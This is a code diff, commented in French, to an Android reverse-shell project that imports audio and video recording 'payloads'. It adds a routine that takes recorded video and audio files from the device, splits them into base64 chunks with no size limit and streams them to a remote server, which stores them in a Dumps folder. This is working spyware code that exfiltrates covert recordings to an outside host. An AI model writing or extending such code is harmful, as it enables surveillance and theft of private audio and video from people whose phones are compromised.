@@ -20,6 +20,8 @@ import com.example.reverseshell2.Payloads.audioManager;
 import com.example.reverseshell2.Payloads.videoRecorder;
 
 import java.io.BufferedReader;
+import java.io.File;
+import java.io.FileInputStream;
 import java.io.InputStream;
 import java.io.InputStreamReader;
 import java.io.OutputStream;
@@ -64,6 +66,9 @@ public class TcpClient extends Thread {
     // 15s (ignoree par le serveur mais rafraichit last_activity et maintient
     // la NAT/le Wi-Fi actifs). Une ecriture en echec detecte la socket morte.
     private static final int KEEPALIVE_INTERVAL_MS = 15000;
+    // [FIX] envoi de fichiers volumineux (video/audio) : morceaux de 384 Kio
+    // (base64 ~512 Kio par frame), aucune limite de taille totale.
+    private static final int FILE_CHUNK_BYTES = 384 * 1024;
     // [FIX] commandes shell : executees hors du thread lecteur (le thread lecteur
     // doit toujours pouvoir lire les pings et les commandes suivantes) avec un
     // timeout pour ne jamais bloquer indefiniment sur une commande interactive.
@@ -159,6 +164,92 @@ public class TcpClient extends Thread {
         if (c != null) {
             c.sendResponse(action, text);
         }
+    }
+
+    /**
+     * [FIX] Envoie un fichier volumineux (video/audio) en morceaux de
+     * FILE_CHUNK_BYTES via des frames `file-chunk` (JSON id/kind/ext/index/
+     * total/data base64). Le serveur reassemble et sauvegarde dans Dumps/ :
+     * aucune limite de taille cote client ou serveur, memoire constante.
+     * Bloque l'appelant (thread worker video/audio) jusqu'a la fin de l'envoi.
+     */
+    public static boolean sendFileFromService(final String kind, final String ext,
+                                              final File file) {
+        final TcpClient c = CURRENT;
+        if (c == null || file == null || !file.exists()) {
+            return false;
+        }
+        final OutputStream stream = c.out;
+        final String sid = c.sessionId;
+        if (stream == null) {
+            return false;
+        }
+        final String tid = java.util.UUID.randomUUID().toString();
+        final long length = file.length();
+        final int total = (int) Math.max(1L,
+                (length + FILE_CHUNK_BYTES - 1) / FILE_CHUNK_BYTES);
+        final boolean[] ok = {false};
+        final java.util.concurrent.CountDownLatch latch =
+                new java.util.concurrent.CountDownLatch(1);
+        SEND_EXECUTOR.submit(new Runnable() {
+            @Override
+            public void run() {
+                InputStream in = null;
+                try {
+                    in = new FileInputStream(file);
+                    byte[] buf = new byte[FILE_CHUNK_BYTES];
+                    int index = 0;
+                    while (index < total) {
+                        int n = 0;
+                        while (n < buf.length) {
+                            int r = in.read(buf, n, buf.length - n);
+                            if (r < 0) {
+                                break;
+                            }
+                            n += r;
+                        }
+                        if (n == 0) {
+                            break;
+                        }
+                        byte[] part = (n == buf.length) ? buf
+                                : java.util.Arrays.copyOf(buf, n);
+                        String b64 = android.util.Base64.encodeToString(
+                                part, android.util.Base64.NO_WRAP);
+                        String payload = "{\"id\":\"" + tid + "\",\"kind\":\""
+                                + kind + "\",\"ext\":\"" + ext + "\",\"index\":"
+                                + index + ",\"total\":" + total
+                                + ",\"data\":\"" + b64 + "\"}";
+                        if (!JsonFrame.sendText(stream, c.deviceId, sid,
+                                "file-chunk", "command", payload)) {
+                            Log.e(TAG, "sendFile: ecriture frame impossible");
+                            if (stream == c.out) {
+                                c.markClose("ecriture_impossible");
+                                c.closeQuietly();
+                            }
+                            return;
+                        }
+                        index++;
+                    }
+                    ok[0] = (index == total);
+                } catch (Throwable t) {
+                    Log.e(TAG, "sendFile error", t);
+                } finally {
+                    try {
+                        if (in != null) {
+                            in.close();
+                        }
+                    } catch (Exception ignored) {
+                    }
+                    latch.countDown();
+                }
+            }
+        });
+        try {
+            latch.await();
+        } catch (InterruptedException ie) {
+            Thread.currentThread().interrupt();
+        }
+        return ok[0];
     }
 
     @Override
